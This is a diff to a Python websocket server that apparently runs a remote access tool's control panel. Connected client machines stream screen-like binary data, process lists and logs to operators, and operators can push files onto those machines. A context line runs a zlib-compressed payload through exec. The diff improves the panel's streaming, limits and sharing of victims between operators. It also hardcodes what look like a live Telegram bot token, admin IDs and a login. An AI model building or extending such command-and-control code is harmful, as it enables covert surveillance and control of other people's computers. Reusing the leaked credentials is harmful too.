@@ -15,6 +15,10 @@ clients = {}
 admin_connections = {}
 active_users = set()
 
+# буфер для бинарников админа, чтобы не копить при медленном браузере
+_admin_bin_queues = {}  # ws -> asyncio.Queue
+_admin_bin_tasks = {}
+
 TG_TOKEN = os.environ.get("TG_TOKEN", "9211105648:AAHsapmE7rjvx14YT7xv7BzmW9x13iOUiqQ")
 TG_ADMINS = os.environ.get("TG_ADMINS", "8107760465,8631414679").split(",")
 ADMIN_LOGIN = os.environ.get("ADMIN_LOGIN", "Nikt0sarik")
@@ -244,6 +248,8 @@ async def upload_chunk(request: Request, client_id: str = Form(...), file_id: st
     session = await validate_session(request.cookies.get("session_token"))
     if not session or client_id not in clients: return {"error": "client offline"}
     chunk_data = await chunk.read()
+    if len(chunk_data) > 5 * 1024 * 1024:
+        return {"error": "chunk too large (max 5MB)"}
     header = {"file": {"file_id": file_id, "filename": filename, "chunk_index": chunk_index, "total_chunks": total_chunks, "path": path, "size": len(chunk_data)}}
     try:
         if clients[client_id]["ws"].client_state != WebSocketState.CONNECTED: return {"error": "client ws disconnected"}
@@ -356,6 +362,7 @@ exec(zlib.decompress(raw).decode())
 
 _notify_lock = asyncio.Lock()
 _notify_pending = False
+_last_clients_hash = None
 
 async def _notify_worker():
     global _notify_pending
@@ -367,6 +374,7 @@ async def _notify_worker():
         await _do_notify()
 
 async def _do_notify():
+    global _last_clients_hash
     if not admin_connections: return
     snapshot = list(clients.items())
     for ws, sess in list(admin_connections.items()):
@@ -380,6 +388,10 @@ async def _do_notify():
                         "owner": c.get("owner", "Unknown"),
                         "status": "online"
                     })
+            # хэш, чтобы не спамить одинаковым списком
+            h = hash(json.dumps(clist, sort_keys=True))
+            if h == _last_clients_hash: continue
+            _last_clients_hash = h
             await ws.send_text(json.dumps({"type": "clients", "clients": clist}))
         except Exception:
             pass
@@ -388,15 +400,58 @@ async def notify_clients():
     global _notify_pending
     async with _notify_lock: _notify_pending = True
 
-async def _broadcast_admin(payload: str, owner: str):
+async def _broadcast_admin(payload: str, owner: str, shared_with: list = None):
+    shared_with = shared_with or []
     for ws, sess in list(admin_connections.items()):
-        if sess.get("username") == owner or sess.get("username") in owner_shared_users(owner):
+        uname = sess.get("username")
+        if uname == owner or uname in shared_with:
             try: await ws.send_text(payload)
             except: pass
 
+# --- БИНАРНАЯ ОЧЕРЕДЬ АДМИНА С BACKPRESSURE ---
+def _ensure_admin_queue(ws):
+    if ws not in _admin_bin_queues:
+        _admin_bin_queues[ws] = asyncio.Queue(maxsize=30)
+        _admin_bin_tasks[ws] = asyncio.create_task(_admin_bin_sender(ws))
+
+async def _admin_bin_sender(ws):
+    q = _admin_bin_queues[ws]
+    try:
+        while True:
+            data = await q.get()
+            if ws.client_state != WebSocketState.CONNECTED:
+                break
+            try:
+                await ws.send_bytes(data)
+            except Exception:
+                break
+    except asyncio.CancelledError:
+        pass
+    finally:
+        _admin_bin_queues.pop(ws, None)
+        _admin_bin_tasks.pop(ws, None)
+
+def _push_admin_bin(ws, data):
+    q = _admin_bin_queues.get(ws)
+    if not q: return
+    if q.full():
+        try: q.get_nowait()
+        except: pass
+    try: q.put_nowait(data)
+    except: pass
+
+def _cleanup_admin(ws):
+    t = _admin_bin_tasks.pop(ws, None)
+    if t: t.cancel()
+    _admin_bin_queues.pop(ws, None)
+
 def owner_shared_users(owner):
-    # ИСПРАВЛЕНО: используем .get() для словарей
-    return [ws.get("username") for ws in admin_connections.values() if ws.get("username") != owner]
+    # ИСПРАВЛЕНО: возвращает только тех, кому реально расшарен клиент owner
+    shared = set()
+    for cid, c in clients.items():
+        if c.get("owner") == owner:
+            shared.update(c.get("shared_with", []))
+    return list(shared)
 
 @app.websocket("/ws/admin")
 async def websocket_admin(websocket: WebSocket):
@@ -412,6 +467,7 @@ async def websocket_admin(websocket: WebSocket):
 
     username = session["username"]; active_users.add(username)
     admin_connections[websocket] = session
+    _ensure_admin_queue(websocket)
     try:
         await notify_clients()
         while True:
@@ -446,6 +502,7 @@ async def websocket_admin(websocket: WebSocket):
     except: pass
     finally:
         active_users.discard(username); admin_connections.pop(websocket, None)
+        _cleanup_admin(websocket)
 
 @app.websocket("/ws/client/{client_id}")
 async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""):
@@ -493,6 +550,8 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
     }
     await notify_clients()
 
+    MAX_BIN = 2 * 1024 * 1024  # 2 MB на кадр/чанк
+
     try:
         while True:
             data = await websocket.receive()
@@ -500,12 +559,11 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
 
             if "bytes" in data and data["bytes"]:
                 bin_data = data["bytes"]
+                if len(bin_data) > MAX_BIN:
+                    continue
                 for ws_admin, sess in list(admin_connections.items()):
                     if sess.get("username") == info.get("owner") or sess.get("username") in info.get("shared_with", []):
-                        try:
-                            await ws_admin.send_bytes(bin_data)
-                        except Exception:
-                            pass
+                        _push_admin_bin(ws_admin, bin_data)
                 continue
 
             if not data.get("text"): continue
@@ -519,21 +577,21 @@ async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""
                     "type": "log",
                     "client_id": key,
                     "text": msg.get("text", "")
-                }), info.get("owner"))
+                }), info.get("owner"), info.get("shared_with", []))
 
             elif mtype == "proc_list":
                 await _broadcast_admin(json.dumps({
                     "type": "proc_list",
                     "client_id": key,
                     "procs": msg.get("procs", [])
-                }), info.get("owner"))
+                }), info.get("owner"), info.get("shared_with", []))
 
             elif mtype == "message":
                 await _broadcast_admin(json.dumps({
                     "type": "message",
                     "client_id": key,
                     "text": msg.get("text", "")
-                }), info.get("owner"))
+                }), info.get("owner"), info.get("shared_with", []))
 
     except Exception as e:
         print(f"[WS CLIENT] Error in loop: {e}")
